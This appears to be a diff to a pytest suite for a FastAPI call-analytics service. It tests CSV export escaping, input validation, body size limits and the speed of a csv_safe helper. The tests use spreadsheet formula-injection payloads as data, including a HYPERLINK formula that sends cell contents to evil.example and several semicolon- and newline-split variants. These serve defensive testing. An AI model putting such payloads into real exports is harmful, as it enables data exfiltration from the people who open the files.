@@ -3,8 +3,10 @@
 import csv
 from datetime import datetime, timedelta
 import io
+import time
 
 from fastapi.testclient import TestClient
+import pytest
 
 from app.config import settings
 
@@ -149,8 +151,9 @@ def test_analytics_overview(client: TestClient, headers):
 
 def test_csv_export_escapes_formulas(client: TestClient, headers):
     leading = new_session(client, headers["agent"], '=HYPERLINK("http://evil.example/?"&A1,"click")')
-    # No quotes or commas: unquoted, a ";"-splitting spreadsheet would see "=HYPERLINK(...)" as a cell.
-    semicolon = new_session(client, headers["agent"], "x;=HYPERLINK(CHAR(104)&A2);")
+    # Spreadsheets in decimal-comma locales (fr, vi) split on ";", where quoting does not protect.
+    for title in ("x;=HYPERLINK(CHAR(104)&A2);", 'x;"=1+1;', "x; =1+1", "x\n=1+1", "x\t@SUM(A1)"):
+        new_session(client, headers["agent"], title)
     assert client.get("/api/analytics/export.csv", headers=headers["agent"]).status_code == 403
     resp = client.get("/api/analytics/export.csv", headers=headers["qa"])
     assert resp.status_code == 200
@@ -158,9 +161,28 @@ def test_csv_export_escapes_formulas(client: TestClient, headers):
     rows = {row[0]: row for row in csv.reader(io.StringIO(resp.text.lstrip("\ufeff")))}
     assert rows["session_id"][:3] == ["session_id", "title", "agent"]
     assert rows[leading][1].startswith("'=HYPERLINK(")
-    # Every field is quoted, so the ";" payload stays inside one quoted cell.
-    raw_line = next(line for line in resp.text.splitlines() if line.startswith(f'"{semicolon}"'))
-    assert ',"x;=HYPERLINK(CHAR(104)&A2);",' in raw_line
+    for delimiter in ",;\t":
+        for row in csv.reader(io.StringIO(resp.text.lstrip("\ufeff")), delimiter=delimiter):
+            assert not [cell for cell in row if cell.lstrip(' "').startswith(("=", "+", "-", "@"))]
+
+
+def test_csv_leaves_the_shares_of_a_call_without_analysed_speech_empty(client: TestClient, headers):
+    silent = new_session(client, headers["agent"], "Silent call")
+    angry = new_session(client, headers["agent"], "Angry call")
+    post_events(client, headers["agent"], angry, [anger(0)])
+    resp = client.get("/api/analytics/export.csv", headers=headers["qa"])
+    rows = {row["session_id"]: row for row in csv.DictReader(io.StringIO(resp.text.lstrip("\ufeff")))}
+    shares = [f"{e}_share" for e in ("anger", "happiness", "neutral", "sadness")]
+    assert [rows[silent][s] for s in shares] == [""] * 4  # unknown, not 0
+    assert float(rows[angry]["anger_share"]) > 0
+
+
+def test_names_of_only_spaces_are_refused(client: TestClient, headers):
+    new_user = {"email": "blank@example.com", "full_name": "   ", "password": "demo-password"}
+    assert client.post("/api/auth/users", headers=headers["admin"], json=new_user).status_code == 422
+    assert client.post("/api/sessions", headers=headers["agent"], json={"title": "  "}).status_code == 422
+    resp = client.post("/api/sessions", headers=headers["agent"], json={"title": "  Trimmed  "})
+    assert resp.json()["title"] == "Trimmed"
 
 
 def test_alert_rules_admin_only(client: TestClient, headers):
@@ -289,6 +311,13 @@ def test_oversized_bodies_are_rejected_before_parsing(client: TestClient, header
     assert client.post("/api/auth/login", content=huge, headers={"Content-Type": "application/json"}).status_code == 413
 
 
+def test_anonymous_sign_in_bodies_have_a_small_limit(client: TestClient):
+    """2 MB of made-up fields took most of a second to parse and refuse, before any throttling."""
+    many = {f"k{i}": 0 for i in range(10_000)}
+    assert client.post("/api/auth/login", json=many).status_code == 413
+    assert client.post("/api/sessions", json=many).status_code != 413  # batches still fit
+
+
 def test_chunked_oversized_body_gets_413_with_cors(client: TestClient):
     def chunks():
         for _ in range(3):
@@ -312,3 +341,35 @@ def test_session_and_alert_lists_come_in_pages(client: TestClient, headers):
     assert [a["id"] for a in client.get("/api/alerts?limit=1&offset=1", headers=qa).json()] == alerts[1:2]
     assert client.get("/api/sessions?limit=0", headers=qa).status_code == 422
     assert client.get("/api/alerts?limit=501", headers=qa).status_code == 422
+
+
+def test_nul_characters_are_a_validation_error(client: TestClient, headers):
+    # PostgreSQL text columns refuse NUL; SQLite would store it, so only validation shows here.
+    resp = client.post("/api/sessions", headers=headers["agent"], json={"title": "a\x00b"})
+    assert resp.status_code == 422
+    assert resp.json()["detail"][0]["loc"][-1] == "title"
+    sid = new_session(client, headers["agent"], "NUL turn")
+    turn = {"speaker": "customer", "locale": "en-US", "start_ms": 0, "end_ms": 500}
+    resp = client.post(f"/api/sessions/{sid}/transcripts", headers=headers["agent"], json={"turns": [
+        {**turn, "client_turn_id": "ok", "text": "hi"}, {**turn, "client_turn_id": "bad", "text": "h\x00i"}]})
+    # The index names the turn, so the extension drops only that one.
+    assert resp.status_code == 422 and resp.json()["detail"][0]["loc"][:3] == ["body", "turns", 1]
+
+
+def test_csv_safe_takes_linear_time_on_long_runs_of_line_breaks():
+    from app.routers.qa import csv_safe
+
+    started = time.perf_counter()
+    assert csv_safe("x" + "\n" * 20_000 + "=1").endswith("\n'=1")
+    csv_safe("x" + "\n" * 20_000 + "y")
+    assert time.perf_counter() - started < 1  # milliseconds; several seconds when quadratic
+    for text in ('x;"=1', "x; \t=1", "x;\u00a0=1", 'x\n" "=1'):
+        assert "'=1" in csv_safe(text)
+
+
+@pytest.mark.parametrize("text", ["=1", " =1", "\u00a0 @x", "\t=1", "-1"])
+def test_csv_safe_guards_a_formula_at_the_start_even_after_spaces(text):
+    from app.routers.qa import csv_safe
+
+    assert csv_safe(text).startswith("'")
+    assert csv_safe("  a = b") == "  a = b"
